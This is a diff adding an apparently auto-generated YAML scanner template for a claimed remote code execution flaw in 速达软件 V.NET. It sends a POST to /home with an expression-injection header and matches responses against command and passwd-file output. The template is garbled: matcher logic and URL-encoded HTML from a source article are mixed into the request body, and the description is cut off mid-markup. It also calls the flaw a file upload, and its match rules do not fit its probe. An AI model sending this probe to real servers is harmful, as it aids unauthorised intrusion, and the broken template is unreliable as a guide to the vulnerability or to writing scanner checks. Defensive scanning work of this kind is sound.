@@ -1,0 +1,83 @@
+Id:
+VulnIde: 'vuln-Tss-4807'
+Name: '速达软件 V.NET-RCE-home'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/home'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+      Content-type: application/x-www-form-urlencoded
+      redirect: %25{123*123}
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - status_code==302 && contains_all(header,"15129")%3C/pre%3E%3Ch2 data-lake-id="kGGDL" id="kGGDL"%3E%3Cspan data-lake-id="u2620bbc1" id="u2620bbc1"%3E0x0 修复建议%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u69abab05" id="u69abab05"%3E%3Cspan data-lake-id="u906abdc5" id="u906abdc5"%3E1、将网络划分为不同的安全区域，以限制 RCE 攻击的潜在影响；%3C/span%3E%3C/p%3E%3Cp data-lake-id="ud413a596" id="ud413a596"%3E%3Cspan data-lake-id="ub397c28d" id="ub397c28d"%3E2、定期检查软件更新，并及时应用安全补丁；%3C/span%3E%3C/p%3E%3Cp data-lake-id="ucabcdb45" id="ucabcdb45"%3E%3Cspan data-lake-id="uf50f95e5" id="uf50f95e5"%3E3、设置安全访问控制策略。%3C/span%3E%3C/p%3E%3Cp data-lake-id="u5af9a311" id="u5af9a311"%3E%3Cspan data-lake-id="u2c086a7a" id="u2c086a7a"%3E%3Cbr /%3E%3Cbr /%3E%3C/span%3E%3C/p%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】速达软件 V.NET-RCE-home
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch2 data-lake-id="XIQoC" id="XIQoC"%3E%3Cspan data-lake-id="ud3ad6656" id="ud3ad6656"%3E免责声明%3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"cXq8s"}"%3E%3C/card%3E%3Cp data-lake-id="uc7aab34f" id="uc7aab34f"%3E%3Cstrong%3E%3Cspan data-lake-id="u6fa9984f" id="u6fa9984f" style="color: #fe2c24"%3E此内容仅供技术交流与学习，请勿用于未经授权的场景。请遵循相关法律与道德规范。任何因使用本文所述技术而引发的法律责任，与本文作者及发布平台无关。如有内容争议或侵权，请及时私信我们！%3C/span%3E%3C/strong%3E%3C/p%3E%3Ccard type="block" name="hr" value="data:{"id":"lVUy4"}"%3E%3C/card%3E%3Ch2 data-lake-id="ozDCM" id="ozDCM"%3E%3Cspan data-lake-id="u42fe2cd8" id="u42fe2cd8"%3E0x01 产品简介%3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"esBJi"}"%3E%3C/card%3E%3Cp data-lake-id="u9f7d2c89" id="u9f7d2c89"%3E%3Cspan data-lake-id="u2b5f171b" id="u2b5f171b"%3E 速达软件专注中小企业管理软件，产品涵盖进销存软件，财务软件，ERP软件，CRM系统，项目管理软件，OA系统，仓库管理软件等，是中小企业管理市场的佼佼者，提供产品、技术、服务等信息，百万企业共同选择。速达软件全系产品存在任意文件上传漏洞，未经身份认证得攻击者可以通过此漏洞上传恶意后门文件，执行任意指令，造成服务器失陷。 %3C/span%3E%3C/p%3E%3Ccard type="b
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5954）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105954
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 速达软件 V.NET-RCE-home
+    Description: |
+      【语料描述】速达软件 V.NET-RCE-home
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch2 data-lake-id="XIQoC" id="XIQoC"%3E%3Cspan data-lake-id="ud3ad6656" id="ud3ad6656"%3E免责声明%3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"cXq8s"}"%3E%3C/card%3E%3Cp data-lake-id="uc7aab34f" id="uc7aab34f"%3E%3Cstrong%3E%3Cspan data-lake-id="u6fa9984f" id="u6fa9984f" style="color: #fe2c24"%3E此内容仅供技术交流与学习，请勿用于未经授权的场景。请遵循相关法律与道德规范。任何因使用本文所述技术而引发的法律责任，与本文作者及发布平台无关。如有内容争议或侵权，请及时私信我们！%3C/span%3E%3C/strong%3E%3C/p%3E%3Ccard type="block" name="hr" value="data:{"id":"lVUy4"}"%3E%3C/card%3E%3Ch2 data-lake-id="ozDCM" id="ozDCM"%3E%3Cspan data-lake-id="u42fe2cd8" id="u42fe2cd8"%3E0x01 产品简介%3C/span%3E%3C/h2%3E%3Ccard type="block" name="hr" value="data:{"id":"esBJi"}"%3E%3C/card%3E%3Cp data-lake-id="u9f7d2c89" id="u9f7d2c89"%3E%3Cspan data-lake-id="u2b5f171b" id="u2b5f171b"%3E 速达软件专注中小企业管理软件，产品涵盖进销存软件，财务软件，ERP软件，CRM系统，项目管理软件，OA系统，仓库管理软件等，是中小企业管理市场的佼佼者，提供产品、技术、服务等信息，百万企业共同选择。速达软件全系产品存在任意文件上传漏洞，未经身份认证得攻击者可以通过此漏洞上传恶意后门文件，执行任意指令，造成服务器失陷。 %3C/span%3E%3C/p%3E%3Ccard type="b
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5954）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5954)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5954). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
